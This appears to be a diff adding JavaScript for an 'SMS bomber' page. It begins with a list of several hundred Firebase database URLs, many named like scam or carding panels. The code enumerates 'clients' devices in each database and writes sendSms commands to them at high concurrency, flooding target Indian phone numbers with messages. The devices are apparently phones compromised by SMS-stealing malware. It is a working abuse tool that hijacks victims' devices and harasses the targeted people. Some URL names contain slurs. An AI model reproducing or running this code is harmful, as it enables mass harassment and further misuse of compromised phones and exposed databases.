+https://sohan-6d9e1-default-rtdb.firebaseio.com
+https://rosan-9a68d-default-rtdb.firebaseio.com
+https://rajanmadarchod-fa98d-default-rtdb.firebaseio.com
+https://autobot-e9a28-default-rtdb.firebaseio.com
+https://himanmi-936db-default-rtdb.firebaseio.com
+https://ariyan-kelvin-default-rtdb.firebaseio.com
+https://ravan-king-e6b0c-default-rtdb.firebaseio.com
+https://omg-d2e7e-default-rtdb.firebaseio.com
+https://badalpaji-default-rtdb.firebaseio.com
+https://abhiyogi-8b07e-default-rtdb.firebaseio.com
+https://sibg8-7ad3b-default-rtdb.firebaseio.com
+https://santosh-3eeca-default-rtdb.firebaseio.com
+https://rt3demoba-default-rtdb.firebaseio.com
+https://hyper-cheat-3f53a-default-rtdb.firebaseio.com
+https://yellow-panel-src-rto-apk-default-rtdb.firebaseio.com
+https://v059-af671-default-rtdb.firebaseio.com
+https://rajkumar-d70d9-default-rtdb.firebaseio.com
+https://fir-project-175f2-default-rtdb.firebaseio.com
+https://rto-10-default-rtdb.firebaseio.com
+https://rpsp-with-gss-1-cf-default-rtdb.firebaseio.com
+https://pm-39-79845-default-rtdb.firebaseio.com
+https://pm118-18701-default-rtdb.firebaseio.com
+https://myappare-58669-default-rtdb.firebaseio.com
+https://jsisbueve-default-rtdb.firebaseio.com
+https://jayho-5e76a-default-rtdb.firebaseio.com
+https://jamtara49-c8bd5-default-rtdb.firebaseio.com
+https://hunyervamp-default-rtdb.firebaseio.com
+https://amepmkisan-default-rtdb.firebaseio.com
+https://ramji-be5c6-default-rtdb.firebaseio.com
+https://kelaiiis-default-rtdb.firebaseio.com
+https://deba-a3b0d-default-rtdb.firebaseio.com
+https://alina28-a35a7-default-rtdb.firebaseio.com
+https://lodarasun-52af9-default-rtdb.firebaseio.com
+https://ajashsingh-4ecd4-default-rtdb.firebaseio.com
+https://kund-c0b31-default-rtdb.firebaseio.com
+https://kajalkumari-4d7a5-default-rtdb.firebaseio.com
+https://saaasaa-c28c1-default-rtdb.firebaseio.com
+https://bibli-roy-default-rtdb.firebaseio.com
+https://somhdhpwe-default-rtdb.firebaseio.com
+https://rajcourierserviceltd-default-rtdb.firebaseio.com
+https://tsus-e947c-default-rtdb.firebaseio.com
+https://sandeep-37852-default-rtdb.firebaseio.com
+https://udey-6ffa8-default-rtdb.firebaseio.com
+https://admin-22-8dbcc-default-rtdb.firebaseio.com
+https://raju-b3e2b-default-rtdb.firebaseio.com
+https://biglak-987eb-default-rtdb.firebaseio.com
+https://vivk-9ab47-default-rtdb.firebaseio.com
+https://online-a2823-default-rtdb.firebaseio.com
+https://senu-cbca6-default-rtdb.firebaseio.com
+https://pollard-71b5c-default-rtdb.firebaseio.com
+https://raja-4455d-default-rtdb.firebaseio.com
+https://r-dx-61302-default-rtdb.firebaseio.com
+https://kali-4610b-default-rtdb.firebaseio.com
+https://pkms-1db86-default-rtdb.firebaseio.com
+https://room-hotel-default-rtdb.firebaseio.com
+https://kuchvipo-default-rtdb.firebaseio.com
+https://jackie-7a125-default-rtdb.firebaseio.com
+https://dev-das-ae1fc-default-rtdb.firebaseio.com
+https://roy7-41c06-default-rtdb.firebaseio.com
+https://kumarbabu-95ebc-default-rtdb.firebaseio.com
+https://janni-bdafd-default-rtdb.firebaseio.com
+https://vsbsvs-default-rtdb.firebaseio.com
+https://roy24-3c33d-default-rtdb.firebaseio.com
+https://jime-10a55-default-rtdb.firebaseio.com
+https://fgvf-7b3ab-default-rtdb.firebaseio.com
+https://dogledost2-default-rtdb.firebaseio.com
+https://backup-89d08-default-rtdb.firebaseio.com
+https://amit-ka-71-default-rtdb.firebaseio.com
+https://rahul-admin-b6ebe-default-rtdb.firebaseio.com
+https://bhartiyajantaparty-58d7a-default-rtdb.europe-west1.firebasedatabase.app
+https://vhhddd-5c8c8-default-rtdb.firebaseio.com
+https://gautam-86b19-default-rtdb.firebaseio.com
+https://lkmns-e53ee-default-rtdb.asia-southeast1.firebasedatabase.app
+https://akdk-f23fa-default-rtdb.firebaseio.com
+https://ro999i-5-default-rtdb.firebaseio.com
+https://monikamandalofficial-d64a4-default-rtdb.firebaseio.com
+https://sarzzy-8e81d-default-rtdb.firebaseio.com
+https://awsome-9d4ff-default-rtdb.firebaseio.com
+https://deepakdblprn-default-rtdb.firebaseio.com
+https://pan3-3413e-default-rtdb.firebaseio.com
+https://pankaj-sir-f9973-default-rtdb.firebaseio.com
+https://rahul-8b7eb-default-rtdb.firebaseio.com
+https://bihari-1465b-default-rtdb.firebaseio.com
+https://my-admin-06-default-rtdb.firebaseio.com
+https://kirtika-efac1-default-rtdb.firebaseio.com
+https://ashokmahra-4a762-default-rtdb.firebaseio.com
+https://bewafa-f42d3-default-rtdb.firebaseio.com
+https://ilohsh-default-rtdb.firebaseio.com
+https://jassi-952bc-default-rtdb.firebaseio.com
+https://juss-pilado-default-rtdb.firebaseio.com
+https://kajumyjann-default-rtdb.firebaseio.com
+https://kalihumai-f9826-default-rtdb.firebaseio.com
+https://kamlusinghaniya-f05d5-default-rtdb.firebaseio.com
+https://mosa-j-default-rtdb.firebaseio.com
+https://orukd-1e1c7-default-rtdb.firebaseio.com
+https://ownerison-3da10-default-rtdb.firebaseio.com
+https://ranjit-58640-default-rtdb.firebaseio.com
+https://rosni-9bb5c-default-rtdb.firebaseio.com
+https://sumnmmn-default-rtdb.firebaseio.com
+https://super-admin-240f4-default-rtdb.firebaseio.com
+https://tekoff-7a789-default-rtdb.firebaseio.com
+https://xxxxz-2e129-default-rtdb.firebaseio.com
+https://harrwp-6be36-default-rtdb.firebaseio.com
+https://bajshehs-b8e74-default-rtdb.firebaseio.com
+https://hfahuususis-default-rtdb.firebaseio.com
+http://customer-support-2-89e52-default-rtdb.firebaseio.com
+http://metabank-3def8-default-rtdb.firebaseio.com
+http://anamikaadminpanel-default-rtdb.firebaseio.com
+http://yono-ad3-default-rtdb.firebaseio.com
+https://niggasionic-default-rtdb.asia-southeast1.firebasedatabase.app
+https://rto8-7f24f-default-rtdb.firebaseio.com
+https://goat-100a8-default-rtdb.firebaseio.com
+https://polti-1317f-default-rtdb.firebaseio.com
+https://ream-13acd-default-rtdb.firebaseio.com
+https://yt01-75a36-default-rtdb.firebaseio.com
+https://amirrr-8a463-default-rtdb.firebaseio.com
+https://admin-sonu-8a567-default-rtdb.firebaseio.com
+https://dusman-abf8b-default-rtdb.firebaseio.com
+https://xkpz-f937a-default-rtdb.firebaseio.com
+https://bhai-138a8-default-rtdb.firebaseio.com
+https://mithun-da-default-rtdb.firebaseio.com
+https://chumma-70293-default-rtdb.firebaseio.com
+https://xxxdrafft-default-rtdb.asia-southeast1.firebasedatabase.app
+https://honey-2104f-default-rtdb.asia-southeast1.firebasedatabase.app
+https://second-wife-2-default-rtdb.firebaseio.com
+https://hospital-new-11-default-rtdb.firebaseio.com
+https://back-b40b7-default-rtdb.asia-southeast1.firebasedatabase.app
+https://good-a7270-default-rtdb.asia-southeast1.firebasedatabase.app
+https://hdfc-chodo-default-rtdb.firebaseio.com
+https://anvith-jaan-default-rtdb.firebaseio.com
+https://badka-85dbd-default-rtdb.firebaseio.com
+https://riya-f1832-default-rtdb.firebaseio.com
+https://priyaknn-3e914-default-rtdb.firebaseio.com
+https://demon-4-default-rtdb.firebaseio.com
+https://benga-7d896-default-rtdb.firebaseio.com
+https://bipin-57f82-default-rtdb.firebaseio.com
+https://maja-1c323-default-rtdb.firebaseio.com
+https://sagarguddu-268cb-default-rtdb.firebaseio.com
+https://akumar-12eb3-default-rtdb.firebaseio.com
+https://sumankr5764-e0ba8-default-rtdb.firebaseio.com
+https://raj-bhai-1c1ad-default-rtdb.firebaseio.com
+https://baba15-default-rtdb.asia-southeast1.firebasedatabase.app
+https://kattapa-7faf3-default-rtdb.firebaseio.com
+https://jujuboorchodi-default-rtdb.firebaseio.com
+https://ak47-e3976-default-rtdb.firebaseio.com
+https://udyydfuuhc-default-rtdb.firebaseio.com
+https://ravindra-d7887-default-rtdb.firebaseio.com
+https://pmnew157-default-rtdb.firebaseio.com
+https://rahudf-default-rtdb.firebaseio.com
+https://raj-panel-3e09a-default-rtdb.firebaseio.com
+https://hkfs-38ed5-default-rtdb.firebaseio.com
+https://biharibhaiya-c718b-default-rtdb.firebaseio.com
+https://mkdg-6a8f6-default-rtdb.firebaseio.com
+https://penal-a93a8-default-rtdb.firebaseio.com
+https://akdk-f23fa-default-rtdb.firebaseio.com
+https://priiieieie-default-rtdb.firebaseio.com
+https://godsbase-7c42e-default-rtdb.firebaseio.com
+https://nomorechor-default-rtdb.firebaseio.com
+https://rahulgandhi-d09ca-default-rtdb.firebaseio.com
+https://cwpiah-default-rtdb.firebaseio.com
+https://medical2-579d3-default-rtdb.firebaseio.com
+https://kali-1b217-default-rtdb.firebaseio.com
+https://prof-b6a64-default-rtdb.firebaseio.com
+https://junaid-cea15-default-rtdb.firebaseio.com
+https://kingu-2dbb9-default-rtdb.firebaseio.com
+https://hghg-6f0a8-default-rtdb.asia-southeast1.firebasedatabase.app
+https://jeko-c11ef-default-rtdb.firebaseio.com
+https://sappu-e8d46-default-rtdb.firebaseio.com
+https://sastaapp-394cd-default-rtdb.firebaseio.com
+https://kishm-1d858-default-rtdb.firebaseio.com
+https://raj-developer-7efe9-default-rtdb.firebaseio.com
+https://maxbhai-b8d3a-default-rtdb.firebaseio.com
+https://tracegod-168d5-default-rtdb.firebaseio.com
+https://dipanshu-bf4d2-default-rtdb.firebaseio.com
+https://novap7-725ff-default-rtdb.firebaseio.com
+https://chfjfj-c2857-default-rtdb.firebaseio.com
+https://smsgrabbeer-default-rtdb.asia-southeast1.firebasedatabase.app
+https://chhnuk05-3188e-default-rtdb.firebaseio.com
+https://ppoi02-default-rtdb.firebaseio.com
+https://phone55-d7d89-default-rtdb.firebaseio.com
+https://raj-admin-nokia-default-rtdb.firebaseio.com
+https://muskhshj-default-rtdb.firebaseio.com
+https://shilpa-e712a-default-rtdb.firebaseio.com
+https://bholanitish-73c07-default-rtdb.firebaseio.com
+https://pablo-5a0d2-default-rtdb.asia-southeast1.firebasedatabase.app
+https://vggogo-79fcb-default-rtdb.firebaseio.com
+https://bandhan2-7jan-default-rtdb.firebaseio.com
+https://customer03support-default-rtdb.firebaseio.com
+https://prof-blast-default-rth.firebaseio.com
+https://amit-ka-71-default-rtdb.firebaseio.com
+https://mustakbhai-798bd-default-rtdb.asia-southeast1.firebasedatabase.app
+https://babuji-efd18-default-rtdb.firebaseio.com
+https://ramess-default-rtdb.firebaseio.com
+https://paisa-8e4f4-default-rtdb.firebaseio.com
+https://myname-cc45a-default-rtdb.firebaseio.com
+https://arunhah-902ef-default-rtdb.firebaseio.com
+https://callmevillen12-default-rtdb.firebaseio.com
+https://rama-eb8cc-default-rtdb.firebaseio.com
+http://beetv-c49c6.firebaseio.com
+http://tournament-e0bb8-default-rtdb.firebaseio.com
+https://carderpanel-default-rtdb.firebaseio.com
+https://jchchc-5f16d-default-rtdb.firebaseio.com
+https://jpicku-47790-default-rtdb.firebaseio.com
+https://jeet-op-default-rtdb.firebaseio.com
+https://zeni-ae60b-default-rtdb.firebaseio.com
+https://simadevi-f42fc-default-rtdb.firebaseio.com
+https://admin-cliwny-default-rtdb.firebaseio.com
+https://yellow-pannel-dadc7-default-rtdb.firebaseio.com
+https://rto-02-apr1106-default-rtdb.firebaseio.com
+https://pint-f465b-default-rtdb.firebaseio.com
+https://tuuui-60b15-default-rtdb.firebaseio.com
+https://uc-op-ca3d2-default-rtdb.firebaseio.com
+https://rolex-carder-default-rtdb.firebaseio.com
+https://business-apps-ba1-8d27c-default-rtdb.firebaseio.com
+https://comkingdir-default-rtdb.firebaseio.com
+https://suman-penal-default-rtdb.firebaseio.com
+https://bulbul8084-9a5df-default-rtdb.firebaseio.com
+https://jkhsadfhjk-default-rtdb.firebaseio.com
+https://iiiii-ade0e-default-rtdb.firebaseio.com
+https://download-b7393-default-rtdb.firebaseio.com
+https://jonisins-52271-default-rtdb.firebaseio.com
+https://no-admin-e0a30-default-rtdb.firebaseio.com
+https://admin-panel-bfcdc-default-rtdb.firebaseio
+https://ueuwuw-default-rtdb.firebaseio.com
+https://priysnshuu-default-rtdb.firebaseio.com
+https://hloo-acc63-default-rtdb.firebaseio.com
+https://ajay-33c1b-default-rtdb.firebaseio.com
+https://hamza-5a3c2-default-rtdb.firebaseio.com
+https://xxx-kumar-default-rtdb.firebaseio.com
+https://arvind-c5b03-default-rtdb.firebaseio.com
+https://rajakk-80ecd-default-rtdb.firebaseio.com
+https://panel-wala-v16-default-rtdb.firebaseio.com
+https://admin-panel-khanashif-default-rtdb.firebaseio.com
+https://888888-979bd-default-rtdb.firebaseio.com
+https://panel123628-default-rtdb.firebaseio.com
+https://rto3-53dc7-default-rtdb.firebaseio.com
+https://yono-sb41-default-rtdb.firebaseio.com
+https://ajna-20fc4-default-rtdb.firebaseio.com
+https://udkudjudj-default-rtdb.firebaseio.com
+https://gadhalalund-default-rtdb.firebaseio.com
+https://sudhir-suexs-seox-default-rtdb.firebaseio.com
+https://dhumm-90a53-default-rtdb.firebaseio.com
+https://sonu-5e324-default-rtdb.firebaseio.com
+https://paro-df7ed-default-rtdb.firebaseio.com
+https://vikram01-c0306-default-rtdb.firebaseio.com
+https://surya-917b9-default-rtdb.firebaseio.com
+https://mahanivip-kituk10-default-rtdb.firebaseio.com
+https://admin-chorsala-default-rtdb.firebaseio.com
+https://tinobiggand-default-rtdb.firebaseio.com
+https://cogulent-default-rtdb.firebaseio.com
+https://rnd5-d583f-default-rtdb.firebaseio.com
+https://ranu-e604c-default-rtdb.firebaseio.com
+https://sbi-project-fcfba-default-rtdb.firebaseio.com
+https://rama-614d4-default-rtdb.firebaseio.com
+https://saiyaraaa-ee8c4-default-rtdb.firebaseio.com
+https://rajxgvxb-default-rtdb.firebaseio.com
+https://gautam-febce-default-rtdb.firebaseio.com
+https://taetan-d810f-default-rtdb.firebaseio.com
+https://naina-singh-default-rtdb.firebaseio.com
+https://hshshhs-51f68-default-rtdb.firebaseio.com
+https://dabu-a08f4-default-rtdb.firebaseio.com
+https://harami-fe6e1-default-rtdb.firebaseio.com
+https://dhiraj2323-2409a-default-rtdb.firebaseio.com
+https://hush-e1f72-default-rtdb.firebaseio.com
+https://a4jaat-208cb-default-rtdb.firebaseio.com
+https://jdjfjiiii-default-rtdb.firebaseio.com
+https://sk-paid-panel-default-rtdb.firebaseio.com
+https://crdio-3cf5c-default-rtdb.firebaseio.com
+https://saniapanel-default-rtdb.firebaseio.com
+https://mr-sapyedr-default-rtdb.firebaseio.com
+https://adsinprogess-default-rtdb.firebaseio.com
+https://ffdfhf-aa168-default-rtdb.firebaseio.com
+https://rto86-feb-26-default-rtdb.firebaseio.com
+https://pm-kishan-b4-default-rtdb.firebaseio.com
+https://raja-bhaiya-64-default-rtdb.firebaseio.com
+https://human-34-kumar-default-rtdb.firebaseio.com
+https://rahulbhai-ff15445-default-rtdb.firebaseio.com
+https://svuhgfgg-default-rtdb.firebaseio.com
+https://pussy-25f3c-default-rtdb.firebaseio.com
+https://aryanhaisharma-f2739-default-rtdb.firebaseio.com
+https://mkdmoo-default-rtdb.firebaseio.com
+https://e0turnament1-default-rtdb.firebaseio.com
+https://helloooookk-default-rtdb.firebaseio.com
+https://mannu-f2b5e-default-rtdb.firebaseio.com
+https://rahul6494-f9457-default-rtdb.firebaseio.com
+https://pnb-one-a13-default-rtdb.firebaseio.com
+https://sher-61c70-default-rtdb.asia-southeast1.firebasedatabase.app
+https://fir-d327e-default-rtdb.firebaseio.com
+https://mewoo-7087f-default-rtdb.asia-southeast1.firebasedatabase.app
+https://suman-7a301-default-rtdb.firebaseio.com
+https://ship-admin-panel-da53b-default-rtdb.firebaseio.com
+https://aditya-5959e-default-rtdb.firebaseio.com
+https://ravikumar-1b0b8-default-rtdb.firebaseio.com
+https://customer4-ca47c-default-rtdb.firebaseio.com
+https://ajuk-4a6ce-default-rtdb.firebaseio.com
+https://maxjoker98-2cdfe-default-rtdb.firebaseio.com
+https://sachin-38c1d-default-rtdb.firebaseio.com
+https://sirsaa-ea24e-default-rtdb.firebaseio.com
+https://customer-19no-10augu-default-rtdb.firebaseio.com
+https://gasbooking-15494-default-rtdb.firebaseio.com
+https://newbhai-99806-default-rtdb.firebaseio.com
+https://ssboss4-default-rtdb.firebaseio.com
+https://rahulrnj-6e235-default-rtdb.firebaseio.com
+https://gollsrka-default-rtdb.firebaseio.com
+https://subhurediff-default-rtdb.firebaseio.com
+https://maxjoker98-2b75f-default-rtdb.firebaseio.com
+`;
+
+/* ═══════════════════════════════════════════════════════════════════════
+   ⚙️ CONFIG & STATE
+   ═══════════════════════════════════════════════════════════════════════ */
+const SEND_CONCURRENCY  = 300;
+const LOAD_TIMEOUT      = 6000;
+const FIRST_DEVICE_WAIT = 4000;
+const RENDER_INTERVAL   = 120;
+const MAX_TASK_ATTEMPTS = 4;
+const MAX_PRODUCE_MULT  = 3;
+
+const state = {
+  devices: [],
+  running: false,
+  stopFlag: false,
+  sent: 0,
+  failed: 0,
+  target: 100,
+  startedAt: 0,
+  renderTimer: null,
+  speedTimer: null,
+  loadPromise: null
+};
+
+const $ = id => document.getElementById(id);
+const numbersInput = $('numbersInput');
+const msgInput     = $('msgInput');
+const numCountEl   = $('numCount');
+const msgCountEl   = $('msgCount');
+const startBtn     = $('startBtn');
+const stopBtn      = $('stopBtn');
+const clearBtn     = $('clearBtn');
+const statusBox    = $('statusBox');
+const statusTag    = $('statusTag');
+const statusText   = $('statusText');
+const progressBar  = $('progressBar');
+const progressPct  = $('progressPct');
+const qFailStat    = $('qFailStat');
+const qSpeedStat   = $('qSpeedStat');
+const statMessages = $('statMessages');
+const statDevices  = $('statDevices');
+const logEl        = $('log');
+const toastEl      = $('toast');
+const targetTag    = $('targetTag');
+
+// Rating Elements
+const stars = document.querySelectorAll('.star');
+const feedbackText = $('feedbackText');
+const submitFeedback = $('submitFeedback');
+const ratingResult = $('ratingResult');
+const ratingMsg = $('ratingMsg');
+
+let currentRating = 0;
+
+/* ── UI Utils ── */
+function randKey(){
+  let s = '';
+  for(let i=0;i<8;i++) s += (Math.random()*36|0).toString(36);
+  return s;
+}
+let toastT = null;
+function toast(t){ toastEl.textContent = t; toastEl.classList.add('show'); if(toastT) clearTimeout(toastT); toastT = setTimeout(()=>toastEl.classList.remove('show'), 1600); }
+
+const logQueue = [];
+function log(msg, type){ logQueue.push({ msg, type }); }
+function flushLogs(){
+  if(!logQueue.length) return;
+  const items = logQueue.splice(0, logQueue.length);
+  const t = new Date().toLocaleTimeString('en-IN', {hour12:false});
+  for(const it of items){
+    const d = document.createElement('div');
+    d.className = 'log-item ' + (it.type || '');
+    d.innerHTML = `<span class="t">${t}</span><span class="m">${it.msg}</span>`;
+    logEl.prepend(d);
+  }
+  while(logEl.children.length > 50) logEl.removeChild(logEl.lastChild);
+}
+
+function normalizeUrl(u){
+  let s = String(u||'').trim();
+  if(!s) return '';
+  s = s.split('?')[0].replace(/\/$/,'');
+  if(!s.startsWith('http')) s = 'https://' + s;
+  return s;
+}
+
+function parseSources(){
+  const lines = String(FIREBASE_URLS||'').split(/\r?\n/);
+  const list = [];
+  const seen = new Set();
+  for(const raw of lines){
+    let line = raw.trim();
+    if(!line || line.startsWith('#')) continue;
+    line = line.replace(/^[-•*]\s*/,'').trim();
+    let url = line, key = '';
+    if(line.includes('|')){ const p = line.split('|'); url = p[0].trim(); key = (p[1]||'').trim(); }
+    else if(line.includes(',')){ const p = line.split(','); url = p[0].trim(); key = p.slice(1).join(',').trim(); }
+    else if(/\s/.test(line)){ const p = line.split(/\s+/); url = p[0].trim(); key = p.slice(1).join(' ').trim(); }
+    url = normalizeUrl(url);
+    if(!url || !/firebaseio\.com|firebasedatabase\.app/.test(url)) continue;
+    if(seen.has(url)) continue;
+    seen.add(url);
+    list.push({ url, key });
+  }
+  return list;
+}
+
+async function fbGet(url, path, key, extra, timeout){
+  const base = normalizeUrl(url);
+  const params = new URLSearchParams(Object.assign({ auth: key || randKey() }, extra||{}));
+  const full = base + '/' + path + '.json?' + params.toString();
+  const ctrl = new AbortController();
+  const timer = setTimeout(()=>ctrl.abort(), timeout || 8000);
+  try{
+    const res = await fetch(full, { signal: ctrl.signal, headers:{Accept:'application/json'} });
+    if(!res.ok){
+      if(res.status === 404) return null;
+      if(res.status === 401 || res.status === 403) throw new Error('PERMISSION_DENIED');
+      throw new Error('HTTP ' + res.status);
+    }
+    return await res.json();
+  } finally { clearTimeout(timer); }
+}
+
+async function loadAllDevicesInBackground(){
+  const sources = parseSources();
+  if(!sources.length){
+    log('⚠️ No Firebase URLs found', 'warn');
+    statusText.textContent = '⚠️ No Firebase URLs found.';
+    return [];
+  }
+  log(`📥 Scanning ${sources.length} Firebase URL(s)…`, 'info');
+  statusText.textContent = `Scanning ${sources.length} Firebase URL(s)…`;
+
+  const found = [];
+  let urlsOk = 0;
+  let firstResolved = false;
+  let resolveFirst;
+  const firstDevicePromise = new Promise(r => { resolveFirst = r; });
+
+  const urlPromises = sources.map(src =>
+    fbGet(src.url, 'clients', src.key, {}, LOAD_TIMEOUT)
+      .then(clients => {
+        urlsOk++;
+        if(!clients || typeof clients !== 'object') return;
+        for(const [deviceId, dev] of Object.entries(clients)){
+          if(!dev || typeof dev !== 'object' || !dev.status) continue;
+          found.push({ url: src.url, key: src.key, deviceId });
+        }
+        state.devices = found;
+        statDevices.textContent = found.length;
+        if(found.length > 0 && !firstResolved){
+          firstResolved = true;
+          resolveFirst(found);
+        }
+      })
+      .catch(() => {})
+  );
+
+  const timeout = new Promise(r => setTimeout(() => { if(!firstResolved){ firstResolved = true; resolveFirst(found); } }, FIRST_DEVICE_WAIT));
+  await Promise.race([firstDevicePromise, timeout]);
+
+  if(found.length > 0){
+    log(`⚡ ${found.length} device(s) ready`, 'ok');
+    statusText.innerHTML = `<b>${found.length}</b> device(s) ready — system online`;
+  }
+
+  Promise.all(urlPromises).then(() => {
+    state.devices = found;
+    log(`✅ Loaded ${found.length} online device(s) · ${urlsOk}/${sources.length} URL(s) ok`, 'ok');
+    statusText.innerHTML = `<b>${found.length}</b> online device(s) ready · ${urlsOk}/${sources.length} URL(s) ok`;
+  }).catch(()=>{});
+
+  return found;
+}
+
+/* ── Data Parsing ── */
+function normalizeNumber(raw){
+  let n = String(raw||'').replace(/[^\d]/g,'');
+  if(n.startsWith('0091')) n = n.slice(4);
+  else if(n.startsWith('91') && n.length === 12) n = n.slice(2);
+  if(n.startsWith('0') && n.length === 11) n = n.slice(1);
+  if(/^[6-9]\d{9}$/.test(n)) n = '91' + n;
+  return n;
+}
+function parseNumbers(raw){
+  const parts = String(raw||'').split(/[\s,;|]+/).map(x=>x.trim()).filter(Boolean);
+  const out = [];
+  const seen = new Set();
+  for(const p of parts){
+    const n = normalizeNumber(p);
+    if(!/^91[6-9]\d{9}$/.test(n) || seen.has(n)) continue;
+    seen.add(n);
+    out.push(n);
+  }
+  return out;
+}
+
+numbersInput.addEventListener('input', () => {
+  const nums = parseNumbers(numbersInput.value);
+  numCountEl.textContent = nums.length + ' Valid';
+});
+msgInput.addEventListener('input', () => {
+  msgCountEl.textContent = msgInput.value.length + ' / 1000';
+});
+clearBtn.addEventListener('click', () => {
+  numbersInput.value = '';
+  numCountEl.textContent = '0 Valid';
+});
+
+/* ── Send Count Selection ── */
+document.querySelectorAll('#chips .chip').forEach(chip => {
+  chip.addEventListener('click', () => {
+    document.querySelectorAll('#chips .chip').forEach(c => c.classList.remove('active'));
+    chip.classList.add('active');
+    state.target = parseInt(chip.getAttribute('data-count')) || 100;
+    targetTag.textContent = state.target.toLocaleString('en-IN');
+  });
+});
+targetTag.textContent = state.target.toLocaleString('en-IN');
+
+/* ── Star Rating Logic ── */
+stars.forEach(star => {
+  star.addEventListener('mouseover', function() {
+    const val = parseInt(this.getAttribute('data-value'));
+    stars.forEach(s => s.classList.toggle('active', parseInt(s.getAttribute('data-value')) <= val));
+  });
+  star.addEventListener('mouseout', function() {
+    stars.forEach(s => s.classList.toggle('active', parseInt(s.getAttribute('data-value')) <= currentRating));
+  });
+  star.addEventListener('click', function() {
+    currentRating = parseInt(this.getAttribute('data-value'));
+    stars.forEach(s => s.classList.toggle('active', parseInt(s.getAttribute('data-value')) <= currentRating));
+  });
+});
+
+/* ── Submit Feedback ── */
+submitFeedback.addEventListener('click', () => {
+  if(currentRating === 0){
+    toast('⭐ Please select a star rating first!');
+    return;
+  }
+  const feedback = feedbackText.value.trim();
+  
+  // Save to localStorage
+  const existing = JSON.parse(localStorage.getItem('dxc_ratings') || '[]');
+  existing.push({ rating: currentRating, feedback, date: new Date().toISOString() });
+  localStorage.setItem('dxc_ratings', JSON.stringify(existing));
+
+  // UI Update
+  ratingMsg.textContent = `Thank you! You rated us ${currentRating} star${currentRating > 1 ? 's' : ''}.`;
+  ratingResult.classList.remove('hidden');
+  
+  // Disable inputs
+  stars.forEach(s => s.style.pointerEvents = 'none');
+  feedbackText.disabled = true;
+  submitFeedback.disabled = true;
+  submitFeedback.textContent = 'Submitted ✓';
+  submitFeedback.style.opacity = '0.5';
+  submitFeedback.style.cursor = 'not-allowed';
+  toast('⭐ Feedback submitted!');
+});
+
+/* ── Main Bomber Logic ── */
+async function hyperBlast(){
+  const numbers = parseNumbers(numbersInput.value);
+  const template = msgInput.value.trim();
+  const target = state.target; 
+
+  if(!numbers.length){ toast('⚠️ Paste at least one number'); return; }
+  if(!template){ toast('⚠️ Type a message'); return; }
+
+  let devices = [...state.devices];
+  if(!devices.length && state.loadPromise){
+    toast('⏳ Waiting for devices…');
+    statusText.textContent = '⏳ Waiting for devices…';
+    await state.loadPromise;
+    devices = [...state.devices];
+  }
+  if(!devices.length){ toast('⚠️ No online devices loaded'); return; }
+
+  state.running = true;
+  state.stopFlag = false;
+  state.sent = 0;
+  state.failed = 0;
+  state.startedAt = Date.now();
+
+  startBtn.disabled = true;
+  startBtn.innerHTML = '<span class="spinner"></span> Bombing…';
+  stopBtn.disabled = false;
+  statusTag.textContent = 'ACTIVE';
+  statusTag.style.color = '#ff9ba9';
+  statusTag.style.borderColor = 'rgba(255,113,136,.3)';
+  statusTag.style.background = 'rgba(255,113,136,.1)';
+
+  log(`💣 BOMBER STARTED: ${target} targets × ${devices.length} device(s)`, 'info');
+  statusText.innerHTML = `Bombing <b>${target}</b> via ${devices.length} device(s)…`;
+
+  let dIdx = 0, sIdx = 0, nIdx = 0;
+  const SIMS = [1, 2];
+  function makeTask(){
+    const dev = devices[dIdx % devices.length];
+    const sim = SIMS[sIdx % SIMS.length];
+    const num = numbers[nIdx % numbers.length];
+    const msg = template.split('{num}').join(num);
+    const body = JSON.stringify({ from: sim, to: num, message: msg, isSended: false });
+    const url = dev.url + '/clients/' + dev.deviceId + '/webhookEvent/sendSms.json?auth=' + (dev.key || randKey());
+    
+    nIdx++;
+    if(nIdx >= numbers.length){ nIdx = 0; sIdx++; }
+    if(sIdx >= SIMS.length){ sIdx = 0; dIdx++; }
+    if(dIdx >= devices.length) dIdx = 0;
+    return { url, body, attempt: 1 };
+  }
+
+  let success = 0, failed = 0, active = 0, produced = 0;
+  const retryQueue = [], freshQueue = [];
+  const MAX_PRODUCE = target * MAX_PRODUCE_MULT;
+
+  function fillFreshQueue(){
+    while(produced < MAX_PRODUCE && (success + active + retryQueue.length + freshQueue.length) < target){
+      freshQueue.push(makeTask()); produced++;
+    }
+  }
+
+  function fire(task){
+    active++;
+    fetch(task.url, {
+      method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: task.body, cache: 'no-store'
+    }).then(res => {
+      if(res.ok){ success++; }
+      else if(task.attempt < MAX_TASK_ATTEMPTS && !state.stopFlag){
+        task.attempt++;
+        if(res.status === 429){ setTimeout(() => { retryQueue.push(task); pump(); }, 400 * task.attempt); return; }
+        retryQueue.push(task);
+      } else { failed++; }
+    }).catch(() => {
+      if(task.attempt < MAX_TASK_ATTEMPTS && !state.stopFlag){ task.attempt++; retryQueue.push(task); }
+      else { failed++; }
+    }).then(() => { active--; pump(); });
+  }
+
+  let finalized = false;
+  function pump(){
+    fillFreshQueue();
+    while(active < SEND_CONCURRENCY && !state.stopFlag){
+      let task = retryQueue.length > 0 ? retryQueue.shift() : (freshQueue.length > 0 ? freshQueue.shift() : null);
+      if(!task) break;
+      fire(task);
+    }
+    if(active === 0 && retryQueue.length === 0 && freshQueue.length === 0){
+      if(success >= target || produced >= MAX_PRODUCE || state.stopFlag) finalize();
+    }
+  }
+
+  function finalize(){
+    if(finalized) return;
+    finalized = true;
+    clearInterval(state.renderTimer);
+    clearInterval(state.speedTimer);
+
+    progressPct.textContent = '100%';
+    progressBar.style.width = '100%';
+    flushLogs();
+
+    state.running = false;
+    startBtn.disabled = false;
+    startBtn.innerHTML = '🚀 Start Bombing';
+    stopBtn.disabled = true;
+    
+    statusTag.textContent = state.stopFlag ? 'STOPPED' : 'COMPLETE';
+    statusTag.style.color = state.stopFlag ? '#fca5a5' : '#70e8b8';
+    statusTag.style.borderColor = state.stopFlag ? 'rgba(255,113,136,.3)' : 'rgba(54,217,154,.3)';
+    statusTag.style.background = state.stopFlag ? 'rgba(255,113,136,.1)' : 'rgba(54,217,154,.1)';
+
+    const el = ((Date.now() - state.startedAt) / 1000).toFixed(1);
+    const avg = Math.round(success / Math.max(0.1, parseFloat(el)));
+    const done = state.stopFlag ? '⏹ Stopped' : (success >= target ? '✅ Target reached' : '✅ Complete');
+    statusText.innerHTML = `${done} · <b>${success}</b> sent · ${failed} failed · ${el}s`;
+    log(`🏁 ${done} · Sent ${success} · Failed ${failed} · ${el}s`, success >= target ? 'ok' : 'warn');
+    toast(state.stopFlag ? '⏹ Stopped' : '✅ Finished');
+  }
+
